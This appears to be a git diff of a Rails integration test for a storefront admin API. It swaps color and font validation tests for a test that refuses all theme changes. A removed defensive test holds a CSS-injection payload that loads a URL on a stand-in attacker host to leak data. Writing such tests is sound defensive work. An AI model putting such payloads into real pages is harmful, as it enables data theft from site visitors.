@@ -171,16 +171,7 @@ class Api::V1::StorefrontsControllerTest < ActionDispatch::IntegrationTest
     patch_payload = {
       storefront_config: {
         store_name: "Carty Premium",
-        tagline: "Elevated Living",
-        theme: "classic",
-        colors: {
-          primary: "#1e3a8a",
-          accent: "#f59e0b"
-        },
-        typography: {
-          font_family: "Outfit",
-          heading_font: "Playfair Display"
-        }
+        tagline: "Elevated Living"
       },
       business_settings: {
         shipping_flat_rate: 60.0,
@@ -200,8 +191,6 @@ class Api::V1::StorefrontsControllerTest < ActionDispatch::IntegrationTest
 
     @org_a.reload
     assert_equal "Carty Premium", @org_a.effective_storefront_config["store_name"]
-    assert_equal "classic", @org_a.effective_storefront_config["theme"]
-    assert_equal "#1e3a8a", @org_a.effective_storefront_config["colors"]["primary"]
     assert_equal 60.0, @org_a.effective_business_settings["shipping_flat_rate"].to_f
     assert_equal 21, @org_a.effective_business_settings["return_window_days"].to_i
   end
@@ -229,44 +218,18 @@ class Api::V1::StorefrontsControllerTest < ActionDispatch::IntegrationTest
   # 4. Input Validation & CSS/XSS Sanitization
   # =========================================================================
 
-  test "invalid color format or CSS injection attempt is rejected" do
-    patch_payload = {
-      storefront_config: {
-        colors: {
-          primary: "red; background: url(http://attacker.com/leak)"
-        }
-      }
-    }
-
-    patch "/api/v1/admin/storefront/config",
-          params: patch_payload,
-          as: :json,
-          headers: auth_headers_for(@admin_a)
-
-    assert_response :unprocessable_entity
-    json = JSON.parse(response.body)
-    assert_equal false, json["success"]
-    assert_match(/colors\.primary must be a valid hex color code/, json["errors"].join)
-  end
-
-  test "disallowed font or theme is rejected" do
-    patch_payload = {
-      storefront_config: {
-        theme: "unsafe_unknown_theme",
-        typography: {
-          font_family: "Comic Sans MS"
-        }
-      }
-    }
-
-    patch "/api/v1/admin/storefront/config",
-          params: patch_payload,
-          as: :json,
-          headers: auth_headers_for(@admin_a)
-
-    assert_response :unprocessable_entity
-    json = JSON.parse(response.body)
-    assert_equal false, json["success"]
+  test "theme settings can't be changed through the admin API" do
+    before = @org_a.effective_storefront_config.slice("theme", "colors", "typography", "layout")
+    [{ colors: { primary: "#000000" } }, { theme: "classic" }, { typography: { font_family: "Outfit" } },
+     { layout: { product_grid_columns: 2 } }].each do |change|
+      patch "/api/v1/admin/storefront/config", params: { storefront_config: change.merge(store_name: "Renamed") },
+                                               as: :json, headers: auth_headers_for(@admin_a)
+      assert_response :unprocessable_entity
+      assert_match(/managed by its developer/, response.parsed_body["error"])
+    end
+    @org_a.reload
+    assert_equal before, @org_a.effective_storefront_config.slice("theme", "colors", "typography", "layout")
+    assert_not_equal "Renamed", @org_a.effective_storefront_config["store_name"], "the whole request is refused"
   end
 
   test "javascript URL in logo_url or navigation path is rejected" do
